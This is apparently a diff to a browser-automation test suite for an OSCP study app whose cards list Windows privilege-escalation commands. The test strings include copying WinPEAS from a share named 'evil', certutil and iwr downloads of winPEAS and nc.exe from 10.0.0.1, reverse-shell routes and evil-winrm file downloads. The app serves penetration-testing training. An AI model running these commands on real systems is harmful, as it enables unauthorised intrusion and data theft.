@@ -393,18 +393,19 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
     w = rv('v3-sa-37')
     chk('WinPEAS card on an RDP box: Remmina, then the tsclient copy, then the file check, then the run',
-        w['on'] == ['RDP'] and w['steps'][5] == '' and w['steps'][6] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
-        and w['steps'][7] == 'cmd /c "if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][8].startswith('start /b'), str(w['steps'][:9]))
-    chk('FIRST LOOK is one command per line, no & chaining, sc.exe not sc',
-        w['steps'][:5] == ['whoami /all', 'systeminfo | findstr /B /C:"OS Name" /C:"OS Version"', 'netstat -ano | findstr LISTENING',
-                           'sc.exe query state= all | findstr /i "SERVICE_NAME"', 'schtasks /query /fo LIST | findstr "TaskName"'], str(w['steps'][:5]))
+        w['on'] == ['RDP'] and w['steps'][1] == '' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
+        and w['steps'][3] == 'cmd /c "if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][4].startswith('start /b'), str(w['steps'][:5]))
+    chk('no FIRST LOOK: the card opens on a pointer step to Situational awareness, then TRANSFER',
+        js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');const b=c.querySelector('.cmd-list > .cmd-block.cmd-step');
+            return !!b&&/Situational awareness first \\(Task 1\\)/.test(b.textContent)&&!!b.querySelector('.step-links button')
+              &&!/FIRST LOOK/.test(c.textContent)&&!data.find(i=>i.id==='v3-sa-37').commands.concat(data.find(i=>i.id==='v3-sa-37').alternatives).some(a=>a.cmd==='whoami /all')"""))
     chk('xfreerdp3 folds under Remmina, certutil and iwr fold under the copy with the share-name note',
         any(c.startswith('xfreerdp3') and 'Remmina is not set up' in t for c, t in w['fold'])
         and any(c.startswith('certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
         and any(c.startswith('powershell -c "iwr') for c, _ in w['fold']), str(w['fold'][:4]))
     chk('no HTTP-route certutil leaks into the RDP view as a primary', not any(c.startswith('certutil') for c in w['steps']))
     chk('the Remmina line is a plain step: text, no code box, badged RUN ON KALI in the card accent',
-        js("""const b=[...document.querySelectorAll('.task-card[data-id="v3-sa-37"] .cmd-block.cmd-step')].find(b=>!b.classList.contains('access-hide'));
+        js("""const b=[...document.querySelectorAll('.task-card[data-id="v3-sa-37"] .cmd-block.cmd-step')].find(b=>!b.classList.contains('access-hide')&&/Remmina/.test(b.textContent));
             return !!b&&getComputedStyle(b.querySelector('.cmd-row')).display==='none'&&/Connect with your Remmina profile/.test(b.textContent)
               &&b.querySelector('.kali-badge').textContent==='RUN ON KALI'
               &&(()=>{const hex=v=>v.trim().replace(/^#(..)(..)(..)$/,(m,r,g,bb)=>'rgb('+parseInt(r,16)+', '+parseInt(g,16)+', '+parseInt(bb,16)+')');const cs=getComputedStyle(b.closest('.task-card'));const bg=getComputedStyle(b.querySelector('.kali-badge')).backgroundColor;return bg===hex(cs.getPropertyValue('--cat-deep'))||bg===hex(cs.getPropertyValue('--cat'))})()"""))
@@ -424,7 +425,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         not any(__import__('re').sub(r"'[^']*'|\"[^\"]*\"|\\d?>&\\d", '', c).count('&') for c in pw['steps'])
         and not any(c.startswith('start /b') or c.startswith('curl ') for c in pw['steps'] + [f for f, _ in pw['fold']])
         and any(c.startswith('iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile') for c, _ in pw['fold'])
-        and 'C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt' in pw['steps'] and 'download C:\\Windows\\Temp\\wp.txt wp.txt' in pw['steps'], str(pw['steps']))
+        and 'C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt' in pw['steps'] and 'download C:/Windows/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
     js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
     chk('cmd route: start /b run, no evil-winrm download', any(c.startswith('start /b') for c in sb['steps']) and not any(c.startswith('download ') for c in sb['steps']), str(sb['steps']))
@@ -513,6 +514,58 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('default from the last route: a reverse shell means dumb', js("return linShellState()") == 'dumb')
     chk('the bar is not on other tabs', js("setPhase('Standalone: Windows Privilege Escalation');renderAll();const b=document.getElementById('lin-shell-bar');return !b||b.hidden"))
     js("localStorage.removeItem('oscp-atlas-linshell');localStorage.removeItem('oscp-atlas-lastroute')")
+
+    # ── 2026-12-11: combined "evil-winrm / rev shell" route split everywhere ──
+    js("""localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');
+          state={version:2,active:0,workspaces:[{...fresh('WS1'),target:'10.0.0.5',os:'windows'}],loot:{creds:[],flags:[]},domainChecks:{},credVal:{}};
+          save();fields();setPage('checklist');renderAll()""")
+    chk('no card keeps the combined "evil-winrm / rev shell" route',
+        not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>[].concat(a.route||[]).includes('evil-winrm / rev shell')))"))
+    order = js("""return ['v4-ad-lowpriv','v3-sa-42d','v3-sa-42c','v3-ad-1','v3-shell-2'].map(id=>JSON.stringify(data.find(i=>i.id===id).routeOrder))""")
+    chk('the five split cards order cmd · PowerShell · RDP', all(o == '["cmd (rev shell)","PowerShell (evil-winrm)","RDP"]' for o in order), str(order))
+    def routeview(cid, route):
+        js("setPhase(arguments[0][0]);rememberCollapse(arguments[0][1],false);setAccessChoice(arguments[0][1],arguments[0][2]);renderAll()",
+           [js("return data.find(i=>i.id===arguments[0]).phase", cid), cid, route]); page.wait_for_timeout(400)
+        return js("""const c=document.querySelector('.task-card[data-id="'+arguments[0]+'"]');
+          return [...c.querySelectorAll('.cmd-block')].filter(b=>!b.closest('.access-hide')&&!b.classList.contains('access-hide')).map(b=>(b.querySelector('code.cmd-code')||{}).textContent||'')""", cid)
+    sp = routeview('v3-shell-2', 'PowerShell (evil-winrm)')
+    chk('Shells & Payloads on PowerShell: Start-Process and Set-Content, no start /b, echo > run.vbs or mshta; iwr -OutFile',
+        any(c.startswith('Start-Process ') for c in sp) and any(c.startswith('Set-Content ') for c in sp)
+        and not any(c.startswith(('start /b', 'echo Set', 'mshta', 'curl ', 'powershell -c "iwr')) for c in sp)
+        and any(c.startswith('iwr http') and '/nc.exe -OutFile' in c for c in sp), str(sp))
+    sc = routeview('v3-shell-2', 'cmd (rev shell)')
+    chk('Shells & Payloads on cmd: start /b, echo > run.vbs, curl -o; no Start-Process / Set-Content / bare iwr',
+        any(c.startswith('start /b') for c in sc) and any(c.startswith('echo Set') for c in sc) and any(c.startswith('curl http') for c in sc)
+        and not any(c.startswith(('Start-Process', 'Set-Content', 'iwr ')) for c in sc), str(sc))
+    kc = routeview('v3-sa-42c', 'cmd (rev shell)')
+    chk('kernel exploits on cmd: Get-HotFix / Get-CimInstance only through powershell -c',
+        not any(c.startswith(('Get-HotFix', 'Get-CimInstance')) for c in kc) and any(c.startswith('powershell -c "Get-HotFix') for c in kc), str(kc))
+    kp = routeview('v3-sa-42d', 'PowerShell (evil-winrm)')
+    chk('internal services on PowerShell: the .NET port scan runs natively, not inside powershell -c "...$_..."',
+        any(c.startswith('1..1024 |') for c in kp) and not any(c.startswith('powershell -c "1..1024') for c in kp), str(kp))
+    js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');setLastRoute('');renderAll()")
+
+    # ── 2026-12-11: one home card per command on a Windows tab, link steps elsewhere ──
+    dup = js("""const seen={};for(const i of data){if(!/Windows/.test(i.phase))continue;
+        for(const a of (i.commands||[]).concat(i.alternatives||[])){const t=a.cmd.trim();if(!t)continue;
+          (seen[i.phase+'|'+t]=seen[i.phase+'|'+t]||new Set()).add(i.id)}}
+        return Object.entries(seen).filter(([k,s])=>s.size>1).map(([k,s])=>k.split('|')[1]+' <- '+[...s].join(','))""")
+    allow = ["xfreerdp3 /v:", 'net localgroup administrators', 'sc.exe qc <ServiceName>', 'sc.exe stop <ServiceName> && sc.exe start <ServiceName>', 'cmdkey /list']
+    chk('Windows tabs: repeated commands are only the allowlisted / role-twin ones',
+        all(any(d.startswith(a) for a in allow) for d in dup), str(dup))
+    links = js("""const L=id=>data.find(i=>i.id===id).commands.concat(data.find(i=>i.id===id).alternatives).filter(a=>a.step&&a.links).flatMap(a=>a.links.map(l=>l[0]));
+        return {sa37:L('v3-sa-37'),k42c:L('v3-sa-42c'),read:L('v4-wpe-read'),pot:L('v3-sa-39'),grp:L('v3-sa-42b'),svc:L('v3-sa-38'),sch:L('v3-sa-40'),post:L('v3-sa-postwin-standalone')}""")
+    chk('the removed copies became link steps to their home cards',
+        {'v3-wpe-0', 'v4-wpe-read'} <= set(links['sa37']) and 'v3-wpe-0' in links['k42c'] and 'v3-sa-39' in links['read']
+        and 'v3-sa-42b' in links['pot'] and 'v3-wpe-1' in links['grp'] and 'v3-wpe-10' in links['svc']
+        and 'v3-wpe-11' in links['sch'] and 'v8-sa-proof-win' in links['post'], str(links))
+
+    # ── 2026-12-11: evil-winrm download/upload use forward slashes ──
+    chk('no evil-winrm download/upload line has a backslash path',
+        not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>/^(download|upload) /.test(a.cmd)&&a.cmd.includes('\\\\')))"))
+    chk('the WinPEAS download line uses forward slashes and notes the launch folder',
+        js("""const a=data.find(i=>i.id==='v3-sa-37').alternatives.find(x=>/^download /.test(x.cmd));
+            return a.cmd==='download C:/Windows/Temp/wp.txt wp.txt'&&/folder you launched evil-winrm from/.test(a.explanation)"""))
 
     chk('no JS errors', not errors, str(errors))
 
